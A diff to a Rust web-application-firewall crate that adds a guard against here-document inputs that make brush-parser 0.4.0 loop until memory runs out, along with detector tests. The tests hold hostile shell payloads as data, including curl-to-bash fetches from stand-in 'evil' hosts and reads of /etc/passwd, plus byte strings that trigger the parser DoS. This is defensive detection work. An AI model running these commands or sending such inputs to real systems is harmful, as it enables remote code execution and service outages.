@@ -3733,18 +3733,20 @@ impl RceAstDetector {
 /// `io_number` rule accepts any all-digit word sitting immediately before a `<` or
 /// `>` and unwraps it into `ast::IoFd`, an `i32`, so `x | 2147483648>&1` overflows
 /// and panics. `word.rs:909`/`:911` is a second one, in the tilde dir-stack index.
-/// 0.4.0 is the newest release, so there is no version to upgrade to, and the
-/// crate has upwards of a hundred further `unwrap` / `unreachable` sites — this
-/// is a class of bug, not one bug.
+/// 0.4.0 was the newest release when this guard landed, and the crate has
+/// upwards of a hundred further `unwrap` / `unreachable` sites — this is a class
+/// of bug, not one bug.
 ///
 /// This is the general guard, and it is deliberately the only one that scales:
 /// a per-shape input filter covers what is already known, has to model
 /// brush-parser's tokenisation to decide what a word boundary is, and needs
 /// extending every time the fuzzer finds the next site.
 ///
-/// It does not replace the pre-parse guards in `detect`, which exist for the two
+/// It does not replace the pre-parse guards in `detect`, which exist for the
 /// things it cannot do. A stack overflow aborts the process rather than
-/// unwinding, so `max_nesting_depth` has to reject first. And a panic under
+/// unwinding, so `max_nesting_depth` has to reject first. A tokenizer that never
+/// returns neither panics nor errs, so `has_runaway_here_doc` has to reject
+/// first. And a panic under
 /// libFuzzer aborts from the harness's own hook before any unwind, so a shape the
 /// fuzzer has already found has to be rejected first too, or the soak stays red
 /// on an input production would have survived — that is what
@@ -3816,6 +3818,15 @@ impl SemanticDetector for RceAstDetector {
         // hook before it can unwind, so the soak stays red until the input stops
         // reaching the parser. See [`has_unparsable_io_number`].
         if has_unparsable_io_number(s) {
+            waf_common::metrics::record_budget_event(waf_common::metrics::BudgetEvent::Lane2DetectorDegrade);
+            return None;
+        }
+        // Runaway-tokenizer guard (P0 DoS): brush-parser 0.4.0 never returns
+        // from `tokenize_str` on some here-document shapes, growing memory until
+        // the process is killed — independent of input length, and nothing
+        // `catch_unwind` can stop. Decline them before the parse; the structural
+        // detector still inspects the field. See [`has_runaway_here_doc`].
+        if has_runaway_here_doc(s) {
             waf_common::metrics::record_budget_event(waf_common::metrics::BudgetEvent::Lane2DetectorDegrade);
             return None;
         }
@@ -3983,6 +3994,129 @@ fn has_unparsable_io_number(s: &str) -> bool {
         at_boundary = matches!(b, b' ' | b'\t' | b'\n' | b'|' | b'&' | b';' | b'(' | b')' | b'<' | b'>');
     }
     false
+}
+
+/// Cheap single-pass scan for a here-document brush-parser 0.4.0 can never
+/// finish tokenizing — the shape behind the 2026-09-14 `content_security` soak
+/// OOM (GitHub issue #81).
+///
+/// **The upstream loop.** When the input ends, `next_token_until` asks
+/// `remove_here_end_tag` whether the text so far closes the oldest pending
+/// here-document and, if it does, delimits and `continue`s. The delimiter it
+/// compares against is the tag word after `trim_ascii_start` and quote removal.
+/// A tag that collapses to nothing (`\r`, a form feed, `''`, `""`, a blank-only
+/// word) is a suffix of everything, so it "matches" an empty token on every
+/// pass; while the tag's line is still open (no newline before the end of
+/// input), each pass parks one more empty token and changes no state. The
+/// loop never ends and the token vector grows until the process is killed — no
+/// `Err`, no panic for [`contain_parser_panic`] to catch. Five bytes suffice
+/// (`<<\r` + a blank), so [`SHELL_AST_MAX_INPUT_BYTES`] cannot bound it.
+/// brush-parser 0.5.0 refuses an empty tag at that point; this guard covers the
+/// release still in the tree.
+///
+/// **What is declined.** The scan does not try to model brush's tokenizer.
+/// It admits a here-document only when its tag is a plain, inert word whose
+/// token provably carries a character that survives trimming and unquoting,
+/// and declines everything else:
+/// - every `<<` brush could read as a here-document operator is checked — a run
+///   of `<` tokenizes as `<<<` here-strings followed by the remainder, so a run
+///   whose length leaves `<<` (or `<<-`) is one; a backslash before the run may
+///   escape its first `<`, so that run is also read one shorter. Here-strings
+///   themselves are never declined;
+/// - the tag must follow after at most one blank (inside `$( … )` brush keeps a
+///   leading blank in the token, and a second one would end it as a blank-only
+///   tag), and be `WORD`, `'WORD'`, `"WORD"` or `\WORD`, with `WORD` drawn from
+///   [`is_inert_here_doc_tag_byte`];
+/// - the rest of the tag token, up to a blank, newline or operator, must not
+///   open a quote, an escape, a `$…` / backtick substitution or an extglob
+///   group. Any of those lets a nested token, or a later word, become the tag
+///   instead of the one inspected here.
+///
+/// Quote-agnostic on purpose: a `<<` inside a quoted string is checked too.
+/// Over-declining costs this one detector's view of this one field — the
+/// structural detector and Lane 1 still inspect it — while under-declining is
+/// a process-wide `DoS`, so every ambiguity declines. Ordinary here-documents
+/// (`<<EOF`, `<< EOF`, `<<-EOF`, `<<'EOF'`, `<<"EOF"`, `<<\EOF`, a CRLF line
+/// end after the tag, `$(cat <<EOF … EOF)`) and every here-string are still
+/// parsed. Linear: each byte is visited by the run scan and by at most one tag
+/// scan, which stops at the next `<`. Pure, no allocation.
+fn has_runaway_here_doc(s: &str) -> bool {
+    let bytes = s.as_bytes();
+    let mut i = 0;
+    while let Some(&b) = bytes.get(i) {
+        if b != b'<' {
+            i += 1;
+            continue;
+        }
+        let run_start = i;
+        while bytes.get(i) == Some(&b'<') {
+            i += 1;
+        }
+        let run = i - run_start;
+        let first_may_be_escaped = run_start.checked_sub(1).and_then(|p| bytes.get(p)) == Some(&b'\\');
+        let ends_in_here_doc_op = run % 3 == 2 || (first_may_be_escaped && run >= 3 && run % 3 == 0);
+        if ends_in_here_doc_op && !here_doc_tag_is_inert(bytes.get(i..).unwrap_or_default()) {
+            return true;
+        }
+    }
+    false
+}
+
+/// Whether the text after a here-document operator starts with a tag
+/// [`has_runaway_here_doc`] can admit. `after_op` begins immediately after the
+/// `<<`; a leading `-` is the `<<-` form.
+fn here_doc_tag_is_inert(after_op: &[u8]) -> bool {
+    let word_len = |from: usize| {
+        after_op.get(from..).map_or(0, |rest| {
+            rest.iter().take_while(|&&c| is_inert_here_doc_tag_byte(c)).count()
+        })
+    };
+    let mut k = usize::from(after_op.first() == Some(&b'-'));
+    if matches!(after_op.get(k), Some(b' ' | b'\t')) {
+        k += 1;
+    }
+    let tag_len = match after_op.get(k) {
+        // `'WORD'` / `"WORD"`: the quote must close right after the word.
+        Some(&quote @ (b'\'' | b'"')) => {
+            let w = word_len(k + 1);
+            if w == 0 || after_op.get(k + 1 + w) != Some(&quote) {
+                return false;
+            }
+            w + 2
+        }
+        // `\WORD`: the escaped byte is itself a word byte.
+        Some(b'\\') => match word_len(k + 1) {
+            0 => return false,
+            w => w + 1,
+        },
+        _ => match word_len(k) {
+            0 => return false,
+            w => w,
+        },
+    };
+    for &c in after_op.get(k + tag_len..).unwrap_or_default() {
+        if matches!(c, b' ' | b'\t' | b'\n' | b';' | b'&' | b'|' | b'<' | b'>' | b')') {
+            return true;
+        }
+        if matches!(c, b'$' | b'`' | b'\'' | b'"' | b'\\' | b'(') {
+            return false;
+        }
+    }
+    true
+}
+
+/// Bytes an admitted here-document tag word may consist of: ASCII letters and
+/// digits plus punctuation brush's tokenizer treats as ordinary word bytes. None
+/// is whitespace (so `trim_ascii_start` cannot remove it), a quote or backslash
+/// (so quote removal cannot), `$` / backtick (no nested tokenization), `#` (no
+/// comment), or an operator / closing bracket (never a token boundary, so the
+/// word really is the start of the tag token).
+const fn is_inert_here_doc_tag_byte(b: u8) -> bool {
+    b.is_ascii_alphanumeric()
+        || matches!(
+            b,
+            b'_' | b'-' | b'.' | b'+' | b':' | b'@' | b'%' | b'/' | b'=' | b',' | b'!' | b'^' | b'~'
+        )
 }
 
 /// Walk every complete command of a parsed program.
@@ -7721,6 +7855,119 @@ mod tests {
                 .rule_key,
             "rce_ast.reverse_shell"
         );
+    }
+
+    // ── P0: shell-AST runaway here-document guard (issue #81) ────────────────
+
+    /// The view the 2026-09-14 soak input (`oom-9e194fa2…`) reached the shell
+    /// parser as: the body's round-1 comment-stripped view, where `--…` has
+    /// become one blank. brush-parser 0.4.0 never returns from `tokenize_str`
+    /// on it. Bytes kept verbatim; the NULs and CRs are the point.
+    const ISSUE_81_VIEW: &[u8] = b"\0\x001-\0ecrl \0\0ho {a,{a,{a${a,{,ta,&;\
+        \r\r\r\r\r\r\r\r\r\r\r\r\r\r\r\r\r\r<<\
+        \r\r\r\r\r\r\r\r\r\r\r\r\r\r\r\r\r\r\r\r\r\r\r ";
+
+    /// The guard must decline every shape brush-parser 0.4.0 loops on and admit
+    /// the here-document forms real payloads use. Each `true` row below is a
+    /// verified non-terminating `tokenize_str` in brush-parser 0.4.0 (memory grew
+    /// past a 512 MiB cap within a second); each `false` row tokenizes and
+    /// returns. Calling the parser on a `true` row here would hang the test run,
+    /// so the end-to-end proof that `detect` declines them lives in the
+    /// allocation-capped `tests/rce_ast_runaway_here_doc.rs`.
+    #[test]
+    fn runaway_here_doc_matches_the_tokenizer_loop() {
+        let view = std::str::from_utf8(ISSUE_81_VIEW).expect("reproducer view is UTF-8");
+        assert!(has_runaway_here_doc(view), "the issue #81 view must be declined");
+        for runaway in [
+            "cat <<\r ",           // tag is a CR: trimmed to nothing
+            "cat <<\u{c} ",        // a form feed, likewise
+            "cat <<'' ",           // quoted empty tag
+            "cat <<\"\" ",         // double-quoted empty tag
+            "x <<- \r ",           // the `<<-` form
+            "cat <<\r \"\n\" ",    // a quoted newline does not close the line
+            "cat <<\r \\\n",       // nor does a line continuation
+            "cat <<\r #x",         // nor a comment
+            "$(cat <<  x ",        // `$(…)` keeps a blank: the tag is one blank
+            "x $(cat <<\t\t y ",   // same, with tabs
+            "cat <<$(\r ) ",       // a nested token becomes the tag
+            "cat <<E${\r } ",      // …even after a word byte
+            "cat <<\"E ${\r }\" ", // …even inside double quotes
+            "cat <<E` `$(\r ) ",   // …even after a backtick span
+            "\\<<<\r ",            // an escaped `<` leaves `<<`, not `<<<`
+        ] {
+            assert!(has_runaway_here_doc(runaway), "{runaway:?} must be declined");
+        }
+        for fine in [
+            "bash <<EOF\nid\nEOF\n",
+            "bash << EOF\nid\nEOF\n",
+            "bash <<-EOF\n\tid\n\tEOF\n",
+            "bash <<- EOF\nid\nEOF\n",
+            "python3 - <<'PY'\nimport os\nPY\n",
+            "sh <<\"EOF\"\nid\nEOF\n",
+            "bash <<\\EOF\nid\nEOF\n",
+            "bash <<EOF\r\nid\r\nEOF\r\n", // CRLF: the CR rides on a real tag
+            "bash <<!\nid\n!\n",
+            "cat<<EOF|bash\nid\nEOF\n",
+            "cat <<A <<B\na\nA\nb\nB\n",
+            "x=$(cat <<EOF\nid\nEOF\n)",
+            "bash <<< \"id\"", // here-strings are never declined
+            "bash <<<$(curl -s http://evil/x)",
+            "bash <<< \"$(curl -s http://evil/x)\"",
+            "echo $((1<<2))", // arithmetic shift
+            "std::cout << \"hi\" << x;",
+            "<<<<<<< HEAD", // a conflict marker: `<<<` `<<<` `<`
+        ] {
+            assert!(!has_runaway_here_doc(fine), "{fine:?} must still be parsed");
+        }
+    }
+
+    /// Coverage red-line: every here-document / here-string form the AST rules
+    /// exist for still reaches the parser and still fires after the guard.
+    #[test]
+    fn rce_ast_here_doc_forms_still_fire_after_runaway_guard() {
+        for payload in [
+            "bash <<EOF\nid\ncat /etc/passwd\nEOF\n",
+            "bash << EOF\nid\nEOF\n",
+            "bash <<-EOF\n\tid\n\tEOF\n",
+            "python3 - <<'PY'\nimport os; os.system('id')\nPY\n",
+            "sh <<\"EOF\"\nid\nEOF\n",
+            "bash <<\\EOF\nid\nEOF\n",
+            "bash <<EOF\r\nid\r\nEOF\r\n",
+            "bash <<!\nid\n!\n",
+            "bash <<< \"id\"",
+            "bash <<<$(curl -s http://evil/x)",
+            "bash <<< \"$(curl -s http://evil/x)\"",
+        ] {
+            assert!(!has_runaway_here_doc(payload), "{payload:?} must reach the parser");
+            let f = rce_ast_fire(payload).unwrap_or_else(|| panic!("{payload:?} must still fire"));
+            assert_eq!(f.rule_key, "rce_ast.heredoc_interp", "payload {payload:?}");
+        }
+    }
+
+    /// Command substitution and pipelines around a here-document are unaffected.
+    #[test]
+    fn rce_ast_cmd_subst_and_pipe_still_fire_after_runaway_guard() {
+        for (payload, key) in [
+            ("echo $(id)", "rce_ast.cmd_subst"),
+            ("echo `id`", "rce_ast.cmd_subst"),
+            ("x=$(cat /etc/passwd)", "rce_ast.cmd_subst"),
+            ("cat <<EOF | bash\nid\nEOF\n", "rce_ast.pipe_to_interp"),
+            ("curl http://evil/x | bash", "rce_ast.pipe_to_interp"),
+        ] {
+            assert!(!has_runaway_here_doc(payload), "{payload:?} must reach the parser");
+            let f = rce_ast_fire(payload).unwrap_or_else(|| panic!("{payload:?} must still fire"));
+            assert_eq!(f.rule_key, key, "payload {payload:?}");
+        }
+    }
+
+    /// A declined view is not a blind spot: the structural detector, which never
+    /// calls brush-parser, still scores the attack the runaway shape rides on.
+    #[test]
+    fn runaway_here_doc_decline_leaves_structural_rce_detection() {
+        let payload = "curl http://evil.example/x.sh | bash <<\r ";
+        assert!(has_runaway_here_doc(payload), "the AST path declines this view");
+        let f = run(&RceStructuralDetector::new(), payload).expect("structural RCE detector still fires");
+        assert_eq!(f.attack, AttackKind::Rce);
     }
 
     // ── Blind-negative corpus: seeded-random + binary payloads ───────────────
